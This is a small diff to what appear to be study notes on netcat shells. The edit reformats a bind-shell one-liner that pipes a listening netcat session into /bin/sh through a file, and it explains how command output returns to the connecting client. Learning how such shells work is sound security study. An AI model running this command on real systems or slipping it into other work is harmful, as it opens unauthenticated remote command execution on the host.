@@ -39,4 +39,4 @@ type "whoami"
 "z" appears on your screen
 ```
 
-nc -lvnp 8080 &lt; /tmp/f | /bin/sh &gt;/tmp/f 2&gt;&amp;1; whatever the shell prints (in /bin/sh) goes into /tmp/f and it goes to nc, what the shell prints is the result of what the client typed in (for eg., whoami --&gt; mykali)
+`nc -lvnp 8080 < /tmp/f | /bin/sh >/tmp/f 2>&1;` whatever the shell prints (in /bin/sh) goes into /tmp/f and it goes to nc, what the shell prints is the result of what the client typed in (for eg., whoami --&gt; mykali)
